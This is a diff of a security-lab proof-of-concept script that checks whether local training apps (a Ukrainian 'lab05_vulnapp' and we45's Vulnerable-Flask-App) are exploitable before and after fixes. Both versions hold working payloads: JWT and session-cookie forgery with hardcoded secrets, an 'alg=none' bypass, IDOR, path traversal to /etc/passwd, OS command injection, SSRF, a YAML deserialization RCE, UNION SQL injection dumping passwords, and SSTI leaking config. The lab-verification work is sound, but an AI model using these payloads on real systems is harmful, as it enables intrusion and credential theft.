@@ -1,190 +1,165 @@
-"""Скрипт підтвердження експлуатації 6 профільних вразливостей (VULN-01..VULN-06) у lab05_vulnapp.
+"""Reproducible PoC verification script for we45/Vulnerable-Flask-App (Variant 17).
 
-Запускається проти http://127.0.0.1:8080 у стані 'before' (lab05_vulnapp_before) та 'after' (lab05_vulnapp_after).
-Порядок перевірок: спочатку не-мутуючі (read-only), потім мутуючі (VULN-02, VULN-04),
-щоб у доказах 'before' ролі користувачів kovalenko та melnyk залишалися 'user'.
+Runs strictly against the local isolated stand at http://127.0.0.1:5050.
+Outputs JSON evidence to evidence/<state>/poc_output.json.
 """
 
 from __future__ import annotations
 
 import argparse
+import base64
 import hashlib
+import hmac
 import json
+import os
 from pathlib import Path
+import time
 
-from flask.json.tag import TaggedJSONSerializer
-from itsdangerous import URLSafeTimedSerializer
 import requests
 
-BASE_URL = "http://127.0.0.1:8080"
-
-# ТЕСТОВИЙ КЛЮЧ - не використовувати поза стендом (лише для перевірки VULN-05)
-KNOWN_WEAK_SECRET = "bpz-docflow-dev-secret-2026"
+BASE_URL = os.environ.get("BASE_URL") or os.environ.get("TARGET_URL") or "http://127.0.0.1:5050"
+ROOT = Path(__file__).resolve().parent.parent
 
 
-def _login(login_name: str, password: str) -> requests.Session:
-    s = requests.Session()
-    s.post(f"{BASE_URL}/login", json={"login": login_name, "password": password}, timeout=5)
-    return s
+def _load_env() -> dict[str, str]:
+    vals: dict[str, str] = {}
+    env_file = ROOT / ".env"
+    if env_file.exists():
+        for raw in env_file.read_text(encoding="utf-8").splitlines():
+            line = raw.strip()
+            if not line or line.startswith("#") or "=" not in line:
+                continue
+            k, v = line.split("=", 1)
+            vals[k.strip()] = v.strip()
+    return vals
 
 
-def _csrf_headers(s: requests.Session) -> dict[str, str]:
-    resp = s.get(f"{BASE_URL}/api/csrf-token", timeout=5)
-    if resp.status_code == 200:
-        tok = resp.json().get("csrf_token", "")
-        if tok:
-            return {"X-CSRF-Token": tok}
-    return {}
+def _b64url(data: bytes) -> str:
+    return base64.urlsafe_b64encode(data).rstrip(b"=").decode("ascii")
 
 
-def forge_flask_cookie(secret_key: str, payload: dict) -> str:
-    serializer = URLSafeTimedSerializer(
-        secret_key=secret_key,
-        salt="cookie-session",
-        serializer=TaggedJSONSerializer(),
-        signer_kwargs={"key_derivation": "hmac", "digest_method": hashlib.sha1},
-    )
-    return serializer.dumps(payload)
+def _forge_hs256(payload: dict, secret: str) -> str:
+    hdr = _b64url(json.dumps({"alg": "HS256", "typ": "JWT"}).encode("utf-8"))
+    body = _b64url(json.dumps(payload).encode("utf-8"))
+    sig = _b64url(hmac.new(secret.encode("utf-8"), f"{hdr}.{body}".encode("ascii"), hashlib.sha256).digest())
+    return f"{hdr}.{body}.{sig}"
 
 
-def _extract_marker(text: str, marker: str, max_len: int = 400) -> str:
-    idx = text.find(marker)
-    if idx != -1:
-        start = max(0, idx - 60)
-        end = min(len(text), idx + len(marker) + 120)
-        return text[start:end]
-    return text[:max_len]
+def _forge_none(payload: dict) -> str:
+    hdr = _b64url(json.dumps({"alg": "none", "typ": "JWT"}).encode("utf-8"))
+    body = _b64url(json.dumps(payload).encode("utf-8"))
+    return f"{hdr}.{body}."
 
 
-def run_all_pocs() -> dict:
-    results = {}
+def _claims(username: str = "admin", sub: str = "1") -> dict:
+    now = int(time.time())
+    return {"sub": sub, "user": username, "iss": "we45", "iat": now, "nbf": now, "exp": now + 3600}
 
-    # 1. VULN-01 (read-only): ВРАЗЛИВІСТЬ 5 (CWE-639) - IDOR: kovalenko читає чужий документ /document/8 (melnyk)
-    s_kov = _login("kovalenko", "koval-2026")
-    r1 = s_kov.get(f"{BASE_URL}/document/8", timeout=5)
-    r1_api = s_kov.get(f"{BASE_URL}/api/document/8", timeout=5)
-    results["VULN-01"] = {
-        "marker": "ВРАЗЛИВІСТЬ 5 (CWE-639)",
-        "name": "Горизонтальний IDOR у /document/8",
-        "request": "GET /document/8 та /api/document/8 (як kovalenko, id=2)",
+
+def run(state: str) -> None:
+    env = _load_env()
+    admin_user = "admin" if state == "before" else (env.get("APP_ADMIN_USER") or "admin")
+    admin_pass = "admin123" if state == "before" else (env.get("APP_ADMIN_PASSWORD") or "admin123")
+    alice_user = env.get("APP_DEMO_USER") or "alice"
+    alice_pass = env.get("APP_DEMO_PASSWORD") or ""
+
+    out: dict[str, dict] = {}
+
+    # VULN-01: unsigned alg=none JWT on GET /get/1
+    none_tok = _forge_none(_claims())
+    r1 = requests.get(f"{BASE_URL}/get/1", headers={"Authorization": none_tok}, timeout=5)
+    out["VULN-01"] = {
+        "marker": "CWE-347 / CWE-639",
+        "name": "Unsigned alg=none JWT bypass on GET /get/1",
         "status_code": r1.status_code,
-        "api_status_code": r1_api.status_code,
-        "response_snippet": _extract_marker(r1_api.text, "CONFIDENTIAL-DOC-8-MELNYK", 500),
-        "exploited": r1.status_code == 200 and "CONFIDENTIAL-DOC-8-MELNYK" in r1.text,
+        "response_snippet": r1.text[:260],
+        "exploited": r1.status_code == 200 and "cc_num" in r1.text,
     }
 
-    # 2. VULN-03 (read-only): ВРАЗЛИВІСТЬ 9 (CWE-22) - Path Traversal у /download
-    r3 = requests.get(f"{BASE_URL}/download", params={"name": "../../etc/passwd"}, timeout=5)
-    r3_auth = s_kov.get(f"{BASE_URL}/download", params={"name": "../../etc/passwd"}, timeout=5)
-    r3_own = s_kov.get(f"{BASE_URL}/download", params={"name": "kovalenko_report.txt"}, timeout=5)
-    results["VULN-03"] = {
-        "marker": "ВРАЗЛИВІСТЬ 9 (CWE-22)",
-        "name": "Обхід каталогів (Path Traversal) у /download",
-        "request": "GET /download?name=../../etc/passwd",
+    # VULN-02: IDOR on GET /get/2 and POST /fetch/customer
+    if state == "before":
+        low_tok = _forge_hs256(_claims(username="lowpriv", sub="999"), "secret")
+    else:
+        rl_u = requests.post(f"{BASE_URL}/login", json={"username": alice_user, "password": alice_pass}, timeout=5)
+        low_tok = rl_u.headers.get("Authorization", "")
+    r2_get = requests.get(f"{BASE_URL}/get/2", headers={"Authorization": low_tok}, timeout=5)
+    r2_post = requests.post(f"{BASE_URL}/fetch/customer", json={"id": 2}, headers={"Authorization": low_tok}, timeout=5)
+    out["VULN-02"] = {
+        "marker": "CWE-639",
+        "name": "IDOR access to customer id=2 on /get/2 and /fetch/customer",
+        "get_status": r2_get.status_code,
+        "post_status": r2_post.status_code,
+        "response_snippet": r2_post.text[:260],
+        "exploited": (r2_get.status_code == 200 or r2_post.status_code == 200) and "cc_num" in r2_post.text,
+    }
+
+    # VULN-03: Forged HS256 JWT with hardcoded secret 'secret'
+    forged_tok = _forge_hs256(_claims(), "secret")
+    r3 = requests.post(f"{BASE_URL}/fetch/customer", json={"id": 1}, headers={"Authorization": forged_tok}, timeout=5)
+    out["VULN-03"] = {
+        "marker": "CWE-798",
+        "name": "JWT forged using hardcoded SECRET_KEY_HMAC='secret'",
         "status_code": r3.status_code,
-        "auth_traversal_status": r3_auth.status_code,
-        "own_file_status": r3_own.status_code,
-        "response_snippet": _extract_marker(r3.text, "root:x:0:0:", 300),
-        "exploited": r3.status_code == 200 and "root:x:0:0:" in r3.text,
+        "response_snippet": r3.text[:260],
+        "exploited": r3.status_code == 200 and "cc_num" in r3.text,
     }
 
-    # 3. VULN-05 (read-only): ВРАЗЛИВІСТЬ 1 (CWE-798/565) - підробка сесійної cookie адміністратора
-    forged = forge_flask_cookie(KNOWN_WEAK_SECRET, {"uid": 1, "login": "admin", "role": "admin"})
-    r5 = requests.get(f"{BASE_URL}/api/me", cookies={"session": forged}, timeout=5)
-    results["VULN-05"] = {
-        "marker": "ВРАЗЛИВІСТЬ 1 (CWE-798 / CWE-565)",
-        "name": "Підробка сесійної cookie через жорстко закодований SECRET_KEY",
-        "request": "GET /api/me з підробленою cookie (uid=1, role=admin)",
-        "status_code": r5.status_code,
-        "response_snippet": r5.text[:250],
-        "exploited": r5.status_code == 200 and '"admin"' in r5.text,
-    }
-
-    # 4. VULN-06 (read-only): ВРАЗЛИВІСТЬ 13 (CWE-862/78) - неавторизований /admin/ping та ін'єкція команд ОС
-    r6 = requests.get(f"{BASE_URL}/admin/ping", params={"host": "127.0.0.1; id"}, timeout=5)
-    s_admin = _login("admin", "admin-lab-2026")
-    r6_admin_cmdi = s_admin.get(f"{BASE_URL}/admin/ping", params={"host": "127.0.0.1; id"}, timeout=5)
-    r6_admin_ok = s_admin.get(f"{BASE_URL}/admin/ping", params={"host": "127.0.0.1"}, timeout=5)
-    results["VULN-06"] = {
-        "marker": "ВРАЗЛИВІСТЬ 13 (CWE-862 / CWE-78)",
-        "name": "Неавторизований /admin/ping та ін'єкція команд ОС (shell=True)",
-        "request": "GET /admin/ping?host=127.0.0.1; id (без входу)",
-        "status_code": r6.status_code,
-        "admin_cmdi_status": r6_admin_cmdi.status_code,
-        "admin_ping_ok_status": r6_admin_ok.status_code,
-        "response_snippet": _extract_marker(r6.text, "uid=", 600),
-        "exploited": r6.status_code == 200 and "uid=" in r6.text,
-    }
-
-    # 5. BONUS SSRF (read-only): ВРАЗЛИВІСТЬ 10 (CWE-918)
-    r_ssrf = s_kov.get(f"{BASE_URL}/fetch", params={"url": "http://internal:5001/secret"}, timeout=5)
-    results["BONUS_SSRF"] = {
-        "marker": "ВРАЗЛИВІСТЬ 10 (CWE-918)",
-        "name": "SSRF до внутрішньої служби internal:5001/secret",
-        "request": "GET /fetch?url=http://internal:5001/secret (як kovalenko)",
-        "status_code": r_ssrf.status_code,
-        "response_snippet": r_ssrf.text[:250],
-        "exploited": r_ssrf.status_code == 200 and "SSRF-FLAG" in r_ssrf.text,
-    }
-
-    # 6. VULN-02 (mutating): ВРАЗЛИВІСТЬ 12 (CWE-862) - відсутність перевірки прав на /admin/users та зміні ролі
-    r2_list = requests.get(f"{BASE_URL}/admin/users?format=json", timeout=5)
-    r2_role = requests.post(f"{BASE_URL}/admin/users/2/role", json={"role": "admin"}, timeout=5)
-    results["VULN-02"] = {
-        "marker": "ВРАЗЛИВІСТЬ 12 (CWE-862)",
-        "name": "Відсутність контролю доступу на /admin/users та зміні ролі",
-        "request": "GET /admin/users?format=json + POST /admin/users/2/role (без входу)",
-        "status_code": r2_list.status_code,
-        "role_status_code": r2_role.status_code,
-        "response_snippet": r2_list.text[:500],
-        "role_response_snippet": r2_role.text[:200],
-        "exploited": r2_list.status_code == 200 and "password_hash" in r2_list.text and r2_role.status_code == 200,
-    }
-
-    # 7. VULN-04 (mutating): ВРАЗЛИВІСТЬ 8 (CWE-352) - CSRF та зміна ролі у POST /profile
-    s_mel = _login("melnyk", "melnyk-2026")
-    r4_before = s_mel.get(f"{BASE_URL}/api/me", timeout=5)
-    r4 = s_mel.post(
-        f"{BASE_URL}/profile",
-        json={"email": "melnyk@docflow.local", "role": "admin"},
+    # VULN-04: Unauthenticated YAML deserialization RCE on POST /yaml_hammer
+    yaml_payload = b"!!python/object/apply:subprocess.check_output [['id']]"
+    r4 = requests.post(
+        f"{BASE_URL}/yaml_hammer",
+        files={"file": ("poc.yml", yaml_payload, "application/x-yaml")},
         timeout=5,
     )
-    r4_csrf_headers = _csrf_headers(s_mel)
-    r4_with_csrf = s_mel.post(
-        f"{BASE_URL}/profile",
-        json={"email": "melnyk@docflow.local", "role": "admin"},
-        headers=r4_csrf_headers,
-        timeout=5,
-    )
-    r4_me = s_mel.get(f"{BASE_URL}/api/me", timeout=5)
-    results["VULN-04"] = {
-        "marker": "ВРАЗЛИВІСТЬ 8 (CWE-352)",
-        "name": "CSRF та неконтрольована зміна ролі у POST /profile",
-        "request": "POST /profile {\"role\":\"admin\"} без CSRF-токена (як melnyk)",
+    uid_pos = r4.text.find("uid=")
+    r4_snip = r4.text[max(0, uid_pos - 40) : uid_pos + 180] if uid_pos >= 0 else r4.text[:300]
+    out["VULN-04"] = {
+        "marker": "CWE-306 / CWE-502",
+        "name": "Unauthenticated unsafe yaml.load() RCE on /yaml_hammer",
         "status_code": r4.status_code,
-        "csrf_role_status": r4_with_csrf.status_code,
-        "me_before": r4_before.text[:200],
-        "me_after": r4_me.text[:200],
-        "exploited": r4.status_code == 200 and '"role":"admin"' in r4_me.text.replace('"role": "admin"', '"role":"admin"'),
+        "response_snippet": r4_snip,
+        "exploited": r4.status_code == 200 and "uid=" in r4.text,
     }
 
-    return results
+    # Login as admin for SQLi check
+    r_login = requests.post(f"{BASE_URL}/login", json={"username": admin_user, "password": admin_pass}, timeout=5)
+    admin_tok = r_login.headers.get("Authorization", "")
 
+    # VULN-05: SQL Injection in POST /search
+    sqli = "' UNION SELECT username, password, 'x' FROM user --"
+    r5 = requests.post(f"{BASE_URL}/search", json={"search": sqli}, headers={"Authorization": admin_tok}, timeout=5)
+    out["VULN-05"] = {
+        "marker": "CWE-89",
+        "name": "SQL injection in POST /search dumping user table",
+        "status_code": r5.status_code,
+        "response_snippet": r5.text[:260],
+        "exploited": r5.status_code == 200 and "admin123" in r5.text,
+    }
 
-def main() -> None:
-    parser = argparse.ArgumentParser(description="Перевірка 6 профільних вразливостей + SSRF у lab05_vulnapp")
-    parser.add_argument("--out", required=True, help="Шлях до вихідного JSON-файлу")
-    args = parser.parse_args()
+    # VULN-06: SSTI in 404 handler (GET /{{7*7}} and GET /{{config}})
+    r6_math = requests.get(f"{BASE_URL}/%7B%7B7*7%7D%7D", timeout=5)
+    r6_cfg = requests.get(f"{BASE_URL}/%7B%7Bconfig%7D%7D", timeout=5)
+    sec_pos = r6_cfg.text.find("SECRET_KEY_HMAC")
+    r6_snip = r6_cfg.text[max(0, sec_pos - 30) : sec_pos + 260] if sec_pos >= 0 else r6_cfg.text[:300]
+    out["VULN-06"] = {
+        "marker": "CWE-1336",
+        "name": "SSTI via render_template_string in 404 error handler",
+        "math_status": r6_math.status_code,
+        "cfg_status": r6_cfg.status_code,
+        "response_snippet": r6_snip,
+        "exploited": ("/49" in r6_math.text) and ("SECRET_KEY_HMAC" in r6_cfg.text),
+    }
 
-    res = run_all_pocs()
-    out_path = Path(args.out)
+    out_path = ROOT / "evidence" / state / "poc_output.json"
     out_path.parent.mkdir(parents=True, exist_ok=True)
-    out_path.write_text(json.dumps(res, ensure_ascii=False, indent=2), encoding="utf-8")
-
-    for vid, info in res.items():
-        state = "EXPLOITED" if info["exploited"] else "BLOCKED"
-        print(f"{vid} [{state}] HTTP={info['status_code']} ({info['marker']}) - {info['name']}")
+    out_path.write_text(json.dumps(out, ensure_ascii=False, indent=2), encoding="utf-8")
+    for k, v in out.items():
+        tag = "EXPLOITED" if v["exploited"] else "BLOCKED"
+        print(f"{k} [{v['marker']}]: {tag}")
 
 
 if __name__ == "__main__":
-    main()
+    ap = argparse.ArgumentParser()
+    ap.add_argument("--state", choices=["before", "after"], required=True)
+    args = ap.parse_args()
+    run(args.state)
